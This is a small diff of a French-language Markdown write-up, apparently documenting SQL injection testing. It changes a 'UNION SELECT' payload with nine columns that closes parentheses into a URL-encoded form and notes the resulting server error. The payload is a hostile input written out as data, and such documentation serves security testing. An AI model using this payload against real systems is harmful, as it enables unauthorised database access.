@@ -97,7 +97,7 @@ q=xyz'
 
 **Test 2**  fermeture des parenthèses + `UNION SELECT` à 9 colonnes :
 ```
-q=xyz')) UNION SELECT 1,2,3,4,5,6,7,8,9-- -
+q=xyz'))+UNION+SELECT+1,2,3,4,5,6,7,8,9--+-
 ```
 → `500 Internal Server Error`
 
